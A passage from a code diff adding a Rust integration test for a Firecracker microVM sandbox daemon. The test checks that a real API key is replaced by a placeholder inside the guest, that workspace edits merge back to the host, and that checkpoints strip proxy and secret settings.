+        eprintln!("skipping live_kvm path-b test: firecracker binary unavailable");
+        return;
+    };
+    if !binary_supports_pumice_apis(&fc_bin) {
+        eprintln!("skipping live_kvm path-b test: firecracker binary lacks pumice APIs");
+        return;
+    }
+
+    let tmp = TempDir::new().unwrap();
+    let sock = tmp.path().join("run").join("pumiced.sock");
+    let state_dir = tmp.path().join("state");
+    let cli = CliArgs::parse_from([
+        "pumiced",
+        "--socket",
+        sock.to_str().unwrap(),
+        "--assets-dir",
+        assets_dir.to_str().unwrap(),
+        "--state-dir",
+        state_dir.to_str().unwrap(),
+        "--firecracker-bin",
+        fc_bin.to_str().unwrap(),
+        "--spare-pool-size",
+        "1",
+        "--disable-prewarm",
+    ]);
+    let spawned = DaemonServer::spawn_with_shutdown(DaemonConfig::from_cli(cli)).unwrap();
+    let mgr = Arc::clone(&spawned.manager);
+    let mut client = SandboxServiceClient::new(connect_channel(&sock).await);
+
+    let real_secret = "sk-live-never-enters-kvm-guest-77777";
+    let mut secret_file = NamedTempFile::new().unwrap();
+    writeln!(secret_file, "{real_secret}").unwrap();
+
+    let host_ws = tmp.path().join("host-ws");
+    fs::create_dir_all(&host_ws).unwrap();
+    fs::write(host_ws.join("hello.txt"), "from-host\n").unwrap();
+
+    // 1. Boot real microVM with NetworkConfig (default-deny + secret placeholder) +
+    //    WorkspaceConfig.
+    let created = client
+        .create_sandbox(CreateSandboxRequest {
+            name: "path-b-kvm".into(),
+            network: Some(NetworkConfig {
+                enabled: true,
+                allowed_hosts: vec!["api.openai.com:443".into()],
+                secrets: vec![SecretPlaceholderConfig {
+                    name: "OPENAI_API_KEY".into(),
+                    allowed_hosts: vec!["api.openai.com".into()],
+                    host_file_path: secret_file.path().to_string_lossy().into_owned(),
+                    ..Default::default()
+                }],
+                deny_connect: false,
+            }),
+            workspace: Some(WorkspaceConfig {
+                host_repo_path: host_ws.to_string_lossy().into_owned(),
+                mount_path: "/workspace".into(),
+                branch: "kvm-ws".into(),
+                ..Default::default()
+            }),
+            ..Default::default()
+        })
+        .await
+        .unwrap()
+        .into_inner()
+        .sandbox
+        .unwrap();
+
+    let net_info = created.network.expect("network info missing");
+    let placeholder = net_info.secret_placeholders["OPENAI_API_KEY"].clone();
+    assert!(placeholder.starts_with("pumice_secret_"));
+    assert_eq!(created.workspace.as_ref().unwrap().branch, "kvm-ws");
+
+    // 2. Run inside real Linux guest: verify env has proxy + placeholder (NEVER real secret) and
+    //    `/workspace/hello.txt` exists without FUSE, then edit it.
+    let mut stream = client
+        .run_command(RunCommandRequest {
+            sandbox_id: created.id.clone(),
+            argv: vec![
+                "/bin/sh".into(),
+                "-c".into(),
+                "echo PROXY=$HTTP_PROXY; echo KEY=$OPENAI_API_KEY; cat /workspace/hello.txt; echo \
+                 from-kvm-guest > /workspace/hello.txt"
+                    .into(),
+            ],
+            ..Default::default()
+        })
+        .await
+        .unwrap()
+        .into_inner();
+    let mut stdout = String::new();
+    while let Some(ev) = stream.next().await {
+        if let Some(run_command_event::Event::Stdout(b)) = ev.unwrap().event {
+            stdout.push_str(&String::from_utf8_lossy(&b));
+        }
+    }
+    assert!(
+        stdout.contains(&format!("PROXY={}", net_info.proxy_url)),
+        "stdout: {stdout}"
+    );
+    assert!(
+        stdout.contains(&format!("KEY={placeholder}")),
+        "stdout: {stdout}"
+    );
+    assert!(stdout.contains("from-host"), "stdout: {stdout}");
+    assert!(
+        !stdout.contains(real_secret),
+        "SECURITY VIOLATION: real secret inside guest!"
+    );
+
+    // 3. Pull modified workspace from real guest and merge back to host directory.
+    let pulled = client
+        .sync_workspace_from_sandbox(SyncWorkspaceFromSandboxRequest {
+            sandbox_id: created.id.clone(),
+            branch: "kvm-ws".into(),
+            guest_path: "/workspace".into(),
+            message: "guest edit".into(),
+            author: "kvm-test".into(),
+        })
+        .await
+        .unwrap()
+        .into_inner();
+    assert_eq!(pulled.diff_from_parent.unwrap().modified, 1);
+
+    let merged = client
+        .merge_back_workspace(MergeBackWorkspaceRequest {
+            target_ref: "kvm-ws".into(),
+            host_dir: host_ws.to_string_lossy().into_owned(),
+            ..Default::default()
+        })
+        .await
+        .unwrap()
+        .into_inner();
+    assert!(merged.applied);
+    assert_eq!(
+        fs::read_to_string(host_ws.join("hello.txt")).unwrap(),
+        "from-kvm-guest\n"
+    );
+
+    // 4. Create checkpoint from this sandbox and fork an OFFLINE child -> verify parent's ephemeral
+    //    proxy URL and secret placeholder were stripped from checkpoint default_env!
+    let cp = client
+        .create_checkpoint(CreateCheckpointRequest {
+            sandbox_id: created.id.clone(),
+            name: "cp-stripped".into(),
+            ..Default::default()
+        })
+        .await
+        .unwrap()
+        .into_inner()
+        .checkpoint
+        .unwrap();
+
+    let offline_child = client
+        .fork_sandbox(ForkSandboxRequest {
+            checkpoint_id: cp.id.clone(),
+            name: "offline-child".into(),
+            ..Default::default()
+        })
+        .await
+        .unwrap()
+        .into_inner()
+        .sandbox
+        .unwrap();
+    assert!(offline_child.network.is_none());
+
+    let mut child_stream = client
+        .run_command(RunCommandRequest {
+            sandbox_id: offline_child.id.clone(),
+            argv: vec![
+                "/bin/sh".into(),
+                "-c".into(),
+                "echo PROXY=${HTTP_PROXY:-EMPTY}; echo KEY=${OPENAI_API_KEY:-EMPTY}".into(),
+            ],
+            ..Default::default()
+        })
+        .await
+        .unwrap()
+        .into_inner();
+    let mut child_out = String::new();
+    while let Some(ev) = child_stream.next().await {
+        if let Some(run_command_event::Event::Stdout(b)) = ev.unwrap().event {
+            child_out.push_str(&String::from_utf8_lossy(&b));
+        }
+    }
+    assert!(
+        child_out.contains("PROXY=EMPTY"),
+        "parent proxy leaked into checkpoint: {child_out}"
+    );
+    assert!(
+        child_out.contains("KEY=EMPTY"),
+        "parent placeholder leaked into checkpoint: {child_out}"
+    );
+
+    // 5. Remove sandboxes and verify zero active proxies remain.
+    client
+        .remove_sandbox(RemoveSandboxRequest {
+            sandbox_id: offline_child.id,
+            force: true,
+        })
+        .await
+        .unwrap();
+    client
+        .remove_sandbox(RemoveSandboxRequest {
+            sandbox_id: created.id,
+            force: true,
+        })
+        .await
+        .unwrap();
+    assert_eq!(mgr.proxies().active_count(), 0);
+
+    let _ = spawned.shutdown_tx.send(());
+    spawned.task.await.unwrap().unwrap();
+}
